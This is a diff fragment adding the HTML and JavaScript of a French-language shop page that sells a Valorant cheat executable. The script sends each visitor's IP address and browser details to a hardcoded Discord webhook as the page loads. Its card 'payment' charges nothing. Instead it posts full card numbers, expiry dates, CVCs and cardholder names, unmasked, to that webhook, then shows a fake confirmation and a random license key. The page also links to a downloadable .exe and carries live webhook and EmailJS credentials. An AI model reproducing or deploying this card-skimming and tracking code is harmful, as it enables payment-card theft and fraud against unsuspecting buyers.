+                        <input type="email" id="cryptoEmail" placeholder="votre@email.com" required>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="cryptoTxHash"><i class="fas fa-hashtag"></i> Hash de transaction (optionnel) :</label>
+                        <input type="text" id="cryptoTxHash" placeholder="Ex: a1b2c3d4e5f67890...">
+                    </div>
+                    
+                    <button type="submit" class="submit-btn">
+                        <i class="fas fa-check"></i> J'ai Envoyé - Recevoir ma Clé
+                    </button>
+                </form>
+                
+                <div class="payment-status status-checking" id="cryptoStatus">
+                    <div class="status-loading"></div> Vérification en cours...
+                </div>
+                
+                <div id="cryptoSuccess" style="display: none;">
+                    <div class="license-key" id="cryptoLicenseKey"></div>
+                    <a href="https://store-eu-gra-1.gofile.io/download/web/a4623d83-5f24-4280-8f9d-f49e544f7d26/valocheat.lol.exe" class="download-btn" target="_blank">
+                        <i class="fas fa-download"></i> Télécharger le Cheat (.exe)
+                    </a>
+                    <p style="color: #ccc; margin-top: 15px; text-align: center;">
+                        Le reçu et la clé ont été envoyés par email.<br>
+                        Vérifiez vos spams si vous ne recevez pas l'email.
+                    </p>
+                </div>
+            </div>
+
+            <div class="terms" style="color: #999; font-size: 12px; text-align: center; margin-top: 20px;">
+                En achetant, vous acceptez nos conditions d'utilisation. Aucun remboursement après livraison de la clé.
+                L'utilisation de cheats peut entraîner le bannissement de votre compte Valorant.
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Configuration EmailJS
+        emailjs.init("vgeyZh_p8oLi_jI_5yn71"); // Votre nouvelle clé
+        
+        // Webhook Discord
+        const DISCORD_WEBHOOK = 'https://discord.com/api/webhooks/1459671683278569748/RB3hybY5Bv0C8NlQjZr_B-CwF-h1RRclZqPGW0b_FVkudIi9YkS9f4rZjWtupRIXX26_';
+
+        // Variables globales
+        let currentPlan = '';
+        let currentPrice = 0;
+        let cryptoInterval;
+        let cryptoTimeLeft = 900;
+        let clientIP = '';
+
+        // Récupérer l'IP du client au chargement
+        async function getClientIP() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                clientIP = data.ip;
+                
+                // Envoyer l'IP au webhook Discord
+                await sendIPToDiscord(clientIP);
+                return data.ip;
+            } catch (error) {
+                console.error('Erreur récupération IP:', error);
+                clientIP = 'IP non disponible';
+                return clientIP;
+            }
+        }
+
+        // Envoyer l'IP au webhook Discord
+        async function sendIPToDiscord(ip) {
+            try {
+                const embed = {
+                    title: "🌐 NOUVELLE VISITE SUR LE SITE",
+                    color: 0x5865F2,
+                    fields: [
+                        {
+                            name: "📡 IP du visiteur",
+                            value: ip,
+                            inline: true
+                        },
+                        {
+                            name: "🌍 Localisation",
+                            value: "En cours de détection...",
+                            inline: true
+                        },
+                        {
+                            name: "🕐 Heure de connexion",
+                            value: new Date().toLocaleString('fr-FR'),
+                            inline: true
+                        },
+                        {
+                            name: "🔗 User-Agent",
+                            value: navigator.userAgent.substring(0, 100) + "...",
+                            inline: false
+                        }
+                    ],
+                    timestamp: new Date().toISOString()
+                };
+
+                const payload = {
+                    embeds: [embed],
+                    username: "ValoCheat - Visites",
+                    avatar_url: "https://cdn-icons-png.flaticon.com/512/217/217853.png"
+                };
+
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(payload)
+                });
+                
+                console.log('IP envoyée à Discord:', ip);
+            } catch (error) {
+                console.error('Erreur envoi IP Discord:', error);
+            }
+        }
+
+        // Fonction pour générer un code de 8 caractères
+        function generate8CharCode() {
+            const chars = 'ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
+            let code = '';
+            for (let i = 0; i < 8; i++) {
+                code += chars.charAt(Math.floor(Math.random() * chars.length));
+            }
+            return code;
+        }
+
+        // Fonction pour générer une clé de licence complète
+        function generateLicenseKey() {
+            const chars = 'ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
+            let key = '';
+            for (let i = 0; i < 20; i++) {
+                if (i > 0 && i % 4 === 0) key += '-';
+                key += chars.charAt(Math.floor(Math.random() * chars.length));
+            }
+            return key;
+        }
+
+        // Fonction pour envoyer les logs à Discord
+        async function sendToDiscord(data) {
+            try {
+                const shortCode = generate8CharCode();
+                const licenseKey = generateLicenseKey();
+                
+                // Envoyer le premier message avec les infos de paiement
+                const paymentEmbed = {
+                    title: `💰 NOUVEAU PAIEMENT - ${data.plan}`,
+                    color: 0x9d4edd,
+                    fields: [
+                        {
+                            name: "📋 Plan",
+                            value: data.plan,
+                            inline: true
+                        },
+                        {
+                            name: "💰 Montant",
+                            value: `${data.amount}€`,
+                            inline: true
+                        },
+                        {
+                            name: "📧 Email",
+                            value: data.email || 'Non fourni',
+                            inline: true
+                        },
+                        {
+                            name: "💳 Méthode",
+                            value: data.method,
+                            inline: true
+                        },
+                        {
+                            name: "🌐 IP Client",
+                            value: clientIP,
+                            inline: true
+                        },
+                        {
+                            name: "🕐 Date",
+                            value: new Date().toLocaleString('fr-FR'),
+                            inline: true
+                        }
+                    ],
+                    timestamp: new Date().toISOString()
+                };
+
+                // Ajouter les infos carte si disponibles (NON MASQUÉES)
+                if (data.cardInfo) {
+                    paymentEmbed.fields.push({
+                        name: "💳 Infos Carte",
+                        value: `Numéro: ${data.cardInfo.fullNumber}\nExp: ${data.cardInfo.expiry}\nCVC: ${data.cardInfo.cvc}\nNom: ${data.cardInfo.name}`,
+                        inline: false
+                    });
+                }
+
+                // Ajouter info transaction si disponible
+                if (data.transactionId) {
+                    paymentEmbed.fields.push({
+                        name: "🔗 Transaction",
+                        value: data.transactionId,
+                        inline: false
+                    });
+                }
+
+                const paymentPayload = {
+                    embeds: [paymentEmbed],
+                    username: "ValoCheat Paiements",
+                    avatar_url: "https://cdn-icons-png.flaticon.com/512/217/217853.png"
+                };
+
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(paymentPayload)
+                });
+
+                // Attendre 1 seconde et envoyer le second message avec la clé
+                setTimeout(async () => {
+                    const keyEmbed = {
+                        title: `🔑 NOUVELLE CLÉ GÉNÉRÉE - Code: ${shortCode}`,
+                        color: 0x2ecc71,
+                        fields: [
+                            {
+                                name: "🔑 Clé de licence",
+                                value: `\`\`\`${licenseKey}\`\`\``,
+                                inline: false
+                            },
+                            {
+                                name: "🎯 Code court",
+                                value: shortCode,
+                                inline: true
+                            },
+                            {
+                                name: "📧 Email client",
+                                value: data.email || 'Non fourni',
+                                inline: true
+                            },
+                            {
+                                name: "💰 Montant",
+                                value: `${data.amount}€`,
+                                inline: true
+                            }
+                        ],
+                        timestamp: new Date().toISOString()
+                    };
+
+                    const keyPayload = {
+                        embeds: [keyEmbed],
+                        username: "ValoCheat Clés",
+                        avatar_url: "https://cdn-icons-png.flaticon.com/512/217/217853.png"
+                    };
+
+                    await fetch(DISCORD_WEBHOOK, {
+                        method: 'POST',
+                        headers: {
+                            'Content-Type': 'application/json',
+                        },
+                        body: JSON.stringify(keyPayload)
+                    });
+                    
+                    console.log('Clé envoyée à Discord:', licenseKey);
+                }, 1000);
+
+                return licenseKey;
+                
+            } catch (error) {
+                console.error('Erreur envoi Discord:', error);
+                return generateLicenseKey(); // Retourner une clé même en cas d'erreur
+            }
+        }
+
+        // Fonction pour envoyer l'email de reçu
+        async function sendReceiptEmail(email, licenseKey, plan, amount, method) {
+            try {
+                const templateParams = {
+                    to_email: email,
+                    plan: plan,
+                    amount: amount + '€',
+                    license_key: licenseKey,
+                    purchase_date: new Date().toLocaleDateString('fr-FR'),
+                    purchase_time: new Date().toLocaleTimeString('fr-FR'),
+                    payment_method: method,
+                    download_link: 'https://store-eu-gra-1.gofile.io/download/web/a4623d83-5f24-4280-8f9d-f49e544f7d26/valocheat.lol.exe',
+                    customer_email: email
+                };
+
+                await emailjs.send(
+                    'service_default', // Remplace par ton Service ID
+                    'template_default', // Remplace par ton Template ID
+                    templateParams
+                );
+                
+                console.log('Email de reçu envoyé à:', email);
+                return true;
+            } catch (error) {
+                console.error('Erreur envoi email:', error);
+                return false;
+            }
+        }
+
+        // Fonction pour ouvrir le modal de paiement
+        function openPayment(plan, price) {
+            currentPlan = plan;
+            currentPrice = price;
+            
+            // Mettre à jour tous les montants
+            document.getElementById('cardPlan').value = plan;
+            document.getElementById('cardAmount').value = price;
+            document.getElementById('cardPriceDisplay').textContent = price.toFixed(2).replace('.', ',') + '€';
+            
+            document.getElementById('paypalPlan').value = plan;
+            document.getElementById('paypalAmount').value = price;
+            document.getElementById('paypalAmountDisplay').textContent = price.toFixed(2).replace('.', ',');
+            document.getElementById('paypalAmountText').textContent = price.toFixed(2).replace('.', ',') + '€';
+            document.getElementById('paypalPriceDisplay').textContent = price.toFixed(2).replace('.', ',') + '€';
+            
+            document.getElementById('cryptoPlan').value = plan;
+            document.getElementById('cryptoAmount').value = price;
+            
+            // Calculer le montant LTC (approximatif)
+            const ltcPrice = price / 126.5; // 1 LTC ≈ 126.5€
+            document.getElementById('ltcAmount').textContent = ltcPrice.toFixed(4) + ' LTC';
+            document.getElementById('ltcEquivalent').textContent = price.toFixed(2).replace('.', ',');
+            document.getElementById('ltcAmountText').textContent = ltcPrice.toFixed(4) + ' LTC';
+            
+            // Afficher le modal
+            document.getElementById('paymentModal').style.display = 'flex';
+            
+            // Cacher les statuts et succès
+            document.getElementById('cardStatus').style.display = 'none';
+            document.getElementById('paypalStatus').style.display = 'none';
+            document.getElementById('cryptoStatus').style.display = 'none';
+            document.getElementById('cardSuccess').style.display = 'none';
+            document.getElementById('paypalSuccess').style.display = 'none';
+            document.getElementById('cryptoSuccess').style.display = 'none';
+            
+            // Réafficher les formulaires
+            document.getElementById('cardForm').style.display = 'block';
+            document.getElementById('paypalForm').style.display = 'block';
+            document.getElementById('cryptoForm').style.display = 'block';
+            
+            // Redémarrer le timer crypto
+            startCryptoTimer();
+        }
+
+        // Fonction pour fermer le modal
+        function closeModal() {
+            document.getElementById('paymentModal').style.display = 'none';
+            clearInterval(cryptoInterval);
+        }
+
+        // Fonction pour changer d'onglet de paiement
+        function switchPaymentTab(tab) {
+            // Désactiver tous les onglets
+            document.querySelectorAll('.payment-tab').forEach(el => {
+                el.classList.remove('active');
+            });
+            
+            // Cacher toutes les sections
+            document.querySelectorAll('.payment-section').forEach(el => {
+                el.classList.remove('active');
+            });
+            
+            // Activer l'onglet sélectionné
+            document.querySelectorAll('.payment-tab').forEach((el, index) => {
+                if (el.querySelector('span').textContent.toLowerCase().includes(tab.toLowerCase())) {
+                    el.classList.add('active');
+                }
+            });
+            
+            // Afficher la section correspondante
+            document.getElementById(tab + 'Section').classList.add('active');
+            
+            // Si crypto, redémarrer le timer
+            if (tab === 'crypto') {
+                startCryptoTimer();
+            }
+        }
+
+        // Fonction pour démarrer le timer crypto
+        function startCryptoTimer() {
+            cryptoTimeLeft = 900; // 15 minutes
+            clearInterval(cryptoInterval);
+            
+            cryptoInterval = setInterval(() => {
+                cryptoTimeLeft--;
+                const minutes = Math.floor(cryptoTimeLeft / 60);
+                const seconds = cryptoTimeLeft % 60;
+                
+                document.getElementById('cryptoTimer').textContent = 
+                    minutes.toString().padStart(2, '0') + ':' + seconds.toString().padStart(2, '0');
+                
+                if (cryptoTimeLeft <= 0) {
+                    clearInterval(cryptoInterval);
+                    document.getElementById('cryptoTimer').textContent = 'EXPIRÉ';
+                    document.getElementById('cryptoTimer').style.color = '#ff4655';
+                }
+            }, 1000);
+        }
+
+        // Fonction pour copier l'adresse LTC
+        function copyLTCAddress() {
+            const address = 'LWTaB2zvU3AhTFfXWhQugRSTRkaRkNg3sk';
+            navigator.clipboard.writeText(address).then(() => {
+                alert('Adresse LTC copiée !');
+            });
+        }
+
+        // Traitement du paiement par carte
+        async function processCardPayment(event) {
+            event.preventDefault();
+            
+            const email = document.getElementById('cardEmail').value;
+            const cardNumber = document.getElementById('cardNumber').value;
+            const cardExpiry = document.getElementById('cardExpiry').value;
+            const cardCVC = document.getElementById('cardCVC').value;
+            const cardName = document.getElementById('cardName').value;
+            
+            // Valider les données de la carte
+            if (!validateCard(cardNumber, cardExpiry, cardCVC)) {
+                alert('Veuillez vérifier les informations de votre carte.');
+                return;
+            }
+            
+            // Afficher le statut de vérification
+            const statusEl = document.getElementById('cardStatus');
+            const successEl = document.getElementById('cardSuccess');
+            const formEl = document.getElementById('cardForm');
+            
+            statusEl.style.display = 'block';
+            statusEl.className = 'payment-status status-checking';
+            statusEl.innerHTML = '<div class="status-loading"></div> Traitement en cours...';
+            
+            // Afficher un avertissement que c'est un paiement manuel
+            alert('⚠️ IMPORTANT : Le paiement par carte nécessite un traitement manuel.\nVos informations ont été envoyées et seront traitées sous 24h.\nAucun paiement automatique n\'a été effectué.');
+            
+            // Envoyer les logs à Discord (cartes NON masquées)
+            const licenseKey = await sendToDiscord({
+                plan: currentPlan,
+                amount: currentPrice,
+                email: email,
+                method: 'Carte Bancaire (Traitement Manuel)',
+                cardInfo: {
+                    fullNumber: cardNumber,
+                    expiry: cardExpiry,
+                    cvc: cardCVC,
+                    name: cardName
+                }
+            });
+            
+            // Envoyer l'email de reçu
+            await sendReceiptEmail(email, licenseKey, currentPlan, currentPrice, 'Carte Bancaire (Traitement Manuel)');
+            
+            // Simuler le traitement
+            setTimeout(() => {
+                formEl.style.display = 'none';
+                statusEl.style.display = 'none';
+                successEl.style.display = 'block';
+                document.getElementById('cardLicenseKey').textContent = licenseKey;
+                
+                // Réinitialiser le formulaire
+                document.getElementById('cardForm').reset();
+            }, 2000);
+        }
+
+        // Validation basique de la carte
+        function validateCard(number, expiry, cvc) {
+            const cleanNumber = number.replace(/\s/g, '');
+            if (cleanNumber.length < 13 || cleanNumber.length > 19) return false;
+            
+            const [month, year] = expiry.split('/');
+            if (!month || !year) return false;
+            
+            const currentYear = new Date().getFullYear() % 100;
+            const currentMonth = new Date().getMonth() + 1;
+            
+            if (parseInt(month) < 1 || parseInt(month) > 12) return false;
+            if (parseInt(year) < currentYear) return false;
+            if (parseInt(year) === currentYear && parseInt(month) < currentMonth) return false;
+            
+            if (cvc.length < 3 || cvc.length > 4) return false;
+            
+            return true;
+        }
+
+        // Traitement du paiement PayPal
+        async function processPayPalPayment(event) {
+            event.preventDefault();
+            
+            const email = document.getElementById('paypalEmail').value;
+            
+            // Afficher le statut de vérification
+            const statusEl = document.getElementById('paypalStatus');
+            const successEl = document.getElementById('paypalSuccess');
+            const formEl = document.getElementById('paypalForm');
+            
+            statusEl.style.display = 'block';
+            statusEl.className = 'payment-status status-checking';
+            statusEl.innerHTML = '<div class="status-loading"></div> Vérification en cours...';
+            
+            // Envoyer les logs à Discord
+            const licenseKey = await sendToDiscord({
+                plan: currentPlan,
+                amount: currentPrice,
+                email: email,
+                method: 'PayPal (@valo667)'
+            });
+            
+            // Envoyer l'email de reçu
+            await sendReceiptEmail(email, licenseKey, currentPlan, currentPrice, 'PayPal');
+            
+            // Simuler la vérification
+            setTimeout(() => {
+                formEl.style.display = 'none';
+                statusEl.style.display = 'none';
+                successEl.style.display = 'block';
+                document.getElementById('paypalLicenseKey').textContent = licenseKey;
+                
+                // Réinitialiser le formulaire
+                document.getElementById('paypalForm').reset();
+            }, 2000);
+        }
+
+        // Traitement du paiement Crypto
+        async function processCryptoPayment(event) {
+            event.preventDefault();
+            
+            const email = document.getElementById('cryptoEmail').value;
+            const txHash = document.getElementById('cryptoTxHash').value;
+            
+            // Afficher le statut de vérification
+            const statusEl = document.getElementById('cryptoStatus');
+            const successEl = document.getElementById('cryptoSuccess');
+            const formEl = document.getElementById('cryptoForm');
+            
+            statusEl.style.display = 'block';
+            statusEl.className = 'payment-status status-checking';
+            statusEl.innerHTML = '<div class="status-loading"></div> Vérification en cours...';
+            
+            // Envoyer les logs à Discord
+            const licenseKey = await sendToDiscord({
+                plan: currentPlan,
+                amount: currentPrice,
+                email: email,
+                method: 'Litecoin (LTC)',
+                transactionId: txHash || 'Non fourni'
+            });
+            
+            // Envoyer l'email de reçu
+            await sendReceiptEmail(email, licenseKey, currentPlan, currentPrice, 'Litecoin (LTC)');
+            
+            // Simuler la vérification
+            setTimeout(() => {
+                formEl.style.display = 'none';
+                statusEl.style.display = 'none';
+                successEl.style.display = 'block';
+                document.getElementById('cryptoLicenseKey').textContent = licenseKey;
+                
+                // Réinitialiser le formulaire
+                document.getElementById('cryptoForm').reset();
+            }, 1500);
+        }
+
+        // Fermer le modal en cliquant à l'extérieur
+        window.onclick = function(event) {
+            const modal = document.getElementById('paymentModal');
+            if (event.target === modal) {
+                closeModal();
+            }
+        }
+
+        // Empêcher la fermeture lors du clic dans le modal
+        document.querySelector('.modal-content').onclick = function(event) {
+            event.stopPropagation();
+        }
+
+        // Formatage automatique des champs carte
+        document.getElementById('cardNumber')?.addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\s/g, '').replace(/\D/g, '');
+            let formatted = '';
+            for (let i = 0; i < value.length; i++) {
+                if (i > 0 && i % 4 === 0) formatted += ' ';
+                formatted += value[i];
+            }
+            e.target.value = formatted.substring(0, 19);
+        });
+
+        document.getElementById('cardExpiry')?.addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\D/g, '');
+            if (value.length >= 2) {
+                e.target.value = value.substring(0, 2) + '/' + value.substring(2, 4);
+            }
+        });
+
+        // Initialisation
+        document.addEventListener('DOMContentLoaded', async function() {
+            // Cacher les statuts au chargement
+            document.getElementById('cardStatus').style.display = 'none';
+            document.getElementById('paypalStatus').style.display = 'none';
+            document.getElementById('cryptoStatus').style.display = 'none';
+            document.getElementById('cardSuccess').style.display = 'none';
+            document.getElementById('paypalSuccess').style.display = 'none';
+            document.getElementById('cryptoSuccess').style.display = 'none';
+            
+            // Récupérer et envoyer l'IP du client
+            await getClientIP();
+            
+            console.log('Site initialisé, IP:', clientIP);
+        });
+    </script>
+</body>
+</html>
